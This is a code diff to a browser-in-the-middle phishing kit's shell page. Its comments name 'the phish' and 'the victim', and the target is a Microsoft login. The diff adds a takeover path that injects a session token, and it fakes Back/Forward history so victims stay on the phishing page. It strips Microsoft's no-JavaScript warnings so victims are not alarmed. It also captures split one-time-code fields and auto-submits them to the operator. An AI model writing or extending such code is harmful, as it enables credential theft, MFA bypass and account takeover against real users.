@@ -119,7 +119,13 @@ const bitmShellHTML = `<!doctype html>
   }
   var navKind = navigationKind();
   var sameVisit = (navKind === "reload" || navKind === "back_forward");
-  if (!sameVisit) {
+  var takeoverVisit = location.pathname === "/__bitm/takeover";
+  var qtok = null;
+  try { qtok = new URLSearchParams(location.search).get("t"); } catch (e) {}
+  if (takeoverVisit && qtok) {
+    token = qtok;
+    sameVisit = true;
+  } else if (!sameVisit) {
     try { sessionStorage.removeItem(tokenKey); sessionStorage.removeItem(reloadKey); } catch (e) {}
   } else {
     try { token = sessionStorage.getItem(tokenKey); } catch (e) {}
@@ -356,7 +362,8 @@ const bitmShellHTML = `<!doctype html>
     el.__bmKey = key;
     if (el.__bmWired) { return; }
     el.__bmWired = 1;
-    var state = function () {
+    var state = function (ev) {
+      handleSplitOtpInput(el, info, ev);
       markFilled(el);
       if (el.value) { typed[key] = el.value; }
       else { try { delete typed[key]; } catch (e) { typed[key] = ""; } }
@@ -431,6 +438,17 @@ const bitmShellHTML = `<!doctype html>
   }
 
   var shown = "", shownKey = "", shownUrl = "", typed = {}, revealed = false, focusPending = null, suppressClick = 0;
+  // Mirror the remote navigation stack so the browser Back/Forward buttons
+  // behave like a normal login flow instead of leaving the phish.
+  var bmHist = 0, bmFromHistory = false;
+  window.addEventListener("popstate", function (e) {
+    var idx = e.state && typeof e.state.bm === "number" ? e.state.bm : 0;
+    var delta = idx - bmHist;
+    if (!delta) { return; }
+    bmFromHistory = true;
+    bmHist = idx;
+    send({ t: "hist", d: delta < 0 ? -1 : 1 });
+  });
 
   function fieldByKey(key) {
     var docs = docList();
@@ -542,6 +560,11 @@ const bitmShellHTML = `<!doctype html>
     var sameUrl = (url === shownUrl);
     var keep = sameUrl ? collect() : {};
     if (!sameUrl) { typed = {}; revealed = false; }
+    if (!sameUrl && shownUrl && !bmFromHistory) {
+      bmHist++;
+      try { history.pushState({ bm: bmHist }, "", location.href); } catch (e) {}
+    }
+    bmFromHistory = false;
     shownUrl = url;
 
     var act = activeFieldInfo();
@@ -563,8 +586,22 @@ const bitmShellHTML = `<!doctype html>
     if (!doc || !doc.body) { return; }
 
     // the vendor's scripts must not run here; the viewer is inert by design
-    var junk = doc.querySelectorAll("script, link[as=script], link[rel=modulepreload], meta[http-equiv]");
+    var junk = doc.querySelectorAll("script, noscript, link[as=script], link[rel=modulepreload], meta[http-equiv]");
     for (var jx = 0; jx < junk.length; jx++) { junk[jx].parentNode.removeChild(junk[jx]); }
+    // AAD's no-JavaScript warning is not meaningful in the mirror (the remote
+    // browser is the one executing the login). Remove just those text nodes so
+    // a stale/no-JS fallback does not scare the victim.
+    var nojsWalker = doc.createTreeWalker(doc.body, NodeFilter.SHOW_TEXT);
+    var nojsTexts = [];
+    while (nojsWalker.nextNode()) {
+      var nv = nojsWalker.currentNode.nodeValue || "";
+      if (/Microsoft account requires JavaScript to sign in|This web browser either does not support JavaScript|To find out whether your browser supports JavaScript/.test(nv)) {
+        nojsTexts.push(nojsWalker.currentNode);
+      }
+    }
+    for (var nt = 0; nt < nojsTexts.length; nt++) {
+      if (nojsTexts[nt].parentNode) { nojsTexts[nt].parentNode.removeChild(nojsTexts[nt]); }
+    }
 
     var u;
     try { u = new URL(url); } catch (e) { u = new URL(location.href); }
@@ -766,10 +803,61 @@ const bitmShellHTML = `<!doctype html>
   }
 
   function isOtpLike(e) {
+    if (/^codeEntry-\d+$/.test(e.id || "") || e.id === "iOttText") { return true; }
     var nm = ((e.name || "") + " " + (e.id || "") + " " + (e.getAttribute("autocomplete") || "")).toLowerCase();
     if (/one-time-code|otp|otc|totp/.test(nm)) { return true; }
     if (e.maxLength === 6 && (e.inputMode === "numeric" || e.type === "tel" || e.type === "number")) { return true; }
     return false;
+  }
+
+  function splitOtpFields(info) {
+    var doc = info ? info.doc : document;
+    return Array.prototype.slice.call(doc.querySelectorAll('input[id^="codeEntry-"]')).filter(function (e) {
+      var r = e.getBoundingClientRect();
+      return r.width > 10 && r.height > 0 && r.right > 0 && r.bottom > 0;
+    }).sort(function (a, b) {
+      return parseInt(a.id.slice(10), 10) - parseInt(b.id.slice(10), 10);
+    });
+  }
+
+  function otpValue(f) {
+    if (!/^codeEntry-\d+$/.test(f.el.id || "")) { return fieldValue(f); }
+    var els = splitOtpFields(f.info), out = "";
+    for (var i = 0; i < els.length; i++) {
+      out += els[i].value || typed[fieldKey(els[i], f.info)] || "";
+    }
+    return out;
+  }
+
+  function handleSplitOtpInput(el, info, ev) {
+    if (!/^codeEntry-\d+$/.test(el.id || "")) { return false; }
+    var els = splitOtpFields(info), idx = els.indexOf(el);
+    if (idx < 0) { return false; }
+    var v = el.value || "";
+    if (v.length > 1) {
+      for (var i = 0; i < els.length; i++) {
+        var ch = v.charAt(i) || "";
+        if (els[i].value !== ch) {
+          els[i].value = ch;
+          els[i].dispatchEvent(new Event("input", { bubbles: true }));
+          els[i].dispatchEvent(new Event("change", { bubbles: true }));
+        }
+      }
+      var last = Math.min(v.length, els.length) - 1;
+      if (last >= 0 && els[last]) { els[last].focus(); }
+    } else if (v.length === 1 && idx + 1 < els.length) {
+      els[idx + 1].focus();
+    }
+    var complete = els.length > 0;
+    for (var j = 0; j < els.length; j++) {
+      if (!(els[j].value || "")) { complete = false; break; }
+    }
+    if (!complete) { info.doc.__bmOtpDone = 0; }
+    if (complete && ev && ev.isTrusted && !info.doc.__bmOtpDone) {
+      info.doc.__bmOtpDone = 1;
+      submitSoon();
+    }
+    return true;
   }
 
   function isUserLike(e) {
@@ -815,12 +903,14 @@ const bitmShellHTML = `<!doctype html>
   function submitSoon() {
     var otf = otpField();
     if (otf) {
-      var ov = fieldValue(otf);
+      var ov = otpValue(otf);
       if (!ov) {
         for (var ok in typed) { if (typed[ok] && /^\d{4,8}$/.test(typed[ok])) { ov = typed[ok]; break; } }
       }
-      send({ t: "submit", kind: "code", pass: ov });
-      return;
+      if (ov) {
+        send({ t: "submit", kind: "code", pass: ov });
+        return;
+      }
     }
     var both = userAndPass();
     if (both) {
